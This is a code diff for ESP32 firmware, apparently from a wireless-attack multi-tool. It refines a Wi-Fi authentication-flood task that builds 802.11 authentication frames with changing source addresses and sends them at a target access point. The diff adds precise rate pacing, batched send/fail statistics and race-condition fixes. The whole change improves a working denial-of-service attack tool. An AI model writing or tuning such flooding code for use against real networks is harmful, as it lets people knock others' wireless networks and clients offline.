@@ -69,6 +69,31 @@ static void build_auth(uint8_t f[30], const uint8_t bssid[6], const uint8_t sa[6
     f[28] = 0x00; f[29] = 0x00;
 }
 
+/* 按绝对截止时间休眠：不把每轮发送耗时累积成节拍漂移（1000Hz tick，1ms 粒度） */
+static void delay_until_us(int64_t deadline_us)
+{
+    int64_t remain = deadline_us - esp_timer_get_time();
+    if (remain <= 0) {
+        return;
+    }
+    uint32_t ms = (uint32_t)((remain + 999) / 1000);
+    vTaskDelay(pdMS_TO_TICKS(ms));
+}
+
+static void stats_flush(uint32_t *ok, uint32_t *fail, int8_t *last_err)
+{
+    portENTER_CRITICAL(&s_lock);
+    s_st.sent += *ok;
+    s_st.failed += *fail;
+    if (*last_err != 0) {
+        s_st.last_err = *last_err;
+    }
+    *ok = 0;
+    *fail = 0;
+    *last_err = 0;
+    portEXIT_CRITICAL(&s_lock);
+}
+
 static void authflood_task(void *arg)
 {
     (void)arg;
@@ -90,8 +115,13 @@ static void authflood_task(void *arg)
 
     uint8_t frame[30];
     uint8_t sa[6];
-    int64_t end_us = s_secs ? (esp_timer_get_time() + (int64_t)s_secs * 1000000LL) : 0;
-    int64_t next_stat_us = esp_timer_get_time() + 1000000LL;
+    const int64_t interval_us = (int64_t)interval * 1000LL;
+    int64_t start_us = esp_timer_get_time();
+    int64_t end_us = s_secs ? (start_us + (int64_t)s_secs * 1000000LL) : 0;
+    int64_t next_stat_us = start_us + 1000000LL;
+    int64_t next_tx_us = start_us;
+    uint32_t ok = 0, fail = 0;
+    int8_t last_err = 0;
     bool logged_err = false;
 
     while (!s_cancel && band_ok && (end_us == 0 || esp_timer_get_time() < end_us)) {
@@ -102,10 +132,10 @@ static void authflood_task(void *arg)
             build_auth(frame, s_bssid, sa);
             err = esp_wifi_80211_tx(WIFI_IF_AP, frame, sizeof(frame), true);
             if (err == ESP_OK) {
-                s_st.sent++;
+                ok++;
             } else {
-                s_st.failed++;
-                s_st.last_err = (int8_t)err;
+                fail++;
+                last_err = (int8_t)err;
                 if (!logged_err) {
                     ESP_LOGW(TAG, "80211_tx failed: %s", esp_err_to_name(err));
                     logged_err = true;
@@ -114,23 +144,44 @@ static void authflood_task(void *arg)
         }
         int64_t now = esp_timer_get_time();
         if (now >= next_stat_us) {
+            stats_flush(&ok, &fail, &last_err);
+            uint32_t sent_total, failed_total;
+            portENTER_CRITICAL(&s_lock);
+            sent_total = s_st.sent;
+            failed_total = s_st.failed;
+            portEXIT_CRITICAL(&s_lock);
             next_stat_us = now + 1000000LL;
             printf("EVT:authflood.stat:{\"sent\":%lu,\"failed\":%lu}\n",
-                   (unsigned long)s_st.sent, (unsigned long)s_st.failed);
+                   (unsigned long)sent_total, (unsigned long)failed_total);
         }
-        vTaskDelay(pdMS_TO_TICKS(interval > 0 ? interval : 1));
+        now = esp_timer_get_time();
+        next_tx_us += interval_us;
+        if (next_tx_us <= now) {
+            next_tx_us = now + interval_us;
+        }
+        if (end_us != 0 && next_tx_us >= end_us) {
+            break;
+        }
+        delay_until_us(next_tx_us);
     }
 
     (void)radio_core_restore_default_ap();
 
+    stats_flush(&ok, &fail, &last_err);
+    bool cancelled = s_cancel;
+    /* 先清本任务的退出状态，再释放 busy；旧任务不再在释放 busy 后写共享变量（防 stop/start 竞争） */
+    portENTER_CRITICAL(&s_lock);
     s_st.running = false;
     s_st.done = true;
-    printf("EVT:task.state:{\"tool\":\"wifi.authflood\",\"state\":\"%s\"}\n",
-           s_cancel ? "cancelled" : "done");
-    chimera_radio_release("wifi.authflood");
-    s_busy = false;
     s_cancel = false;
+    portEXIT_CRITICAL(&s_lock);
+    printf("EVT:task.state:{\"tool\":\"wifi.authflood\",\"state\":\"%s\"}\n",
+           cancelled ? "cancelled" : "done");
+    chimera_radio_release("wifi.authflood");
+    portENTER_CRITICAL(&s_lock);
+    s_busy = false;
     s_task = NULL;
+    portEXIT_CRITICAL(&s_lock);
     vTaskDelete(NULL);
 }
 
@@ -187,9 +238,13 @@ static esp_err_t authflood_run(int argc, char **argv)
         return ESP_ERR_INVALID_STATE;
     }
 
+    portENTER_CRITICAL(&s_lock);
+    if (s_busy) {
+        portEXIT_CRITICAL(&s_lock);
+        return ESP_ERR_INVALID_STATE;
+    }
     s_busy = true;
     s_cancel = false;
-    portENTER_CRITICAL(&s_lock);
     s_st.running = true;
     s_st.done = false;
     s_st.sent = 0;
@@ -198,8 +253,10 @@ static esp_err_t authflood_run(int argc, char **argv)
     portEXIT_CRITICAL(&s_lock);
 
     if (xTaskCreate(authflood_task, "authflood", AUTHFLOOD_TASK_STACK, NULL, AUTHFLOOD_TASK_PRIO, &s_task) != pdPASS) {
+        portENTER_CRITICAL(&s_lock);
         s_busy = false;
         s_st.running = false;
+        portEXIT_CRITICAL(&s_lock);
         chimera_radio_release("wifi.authflood");
         return ESP_ERR_NO_MEM;
     }
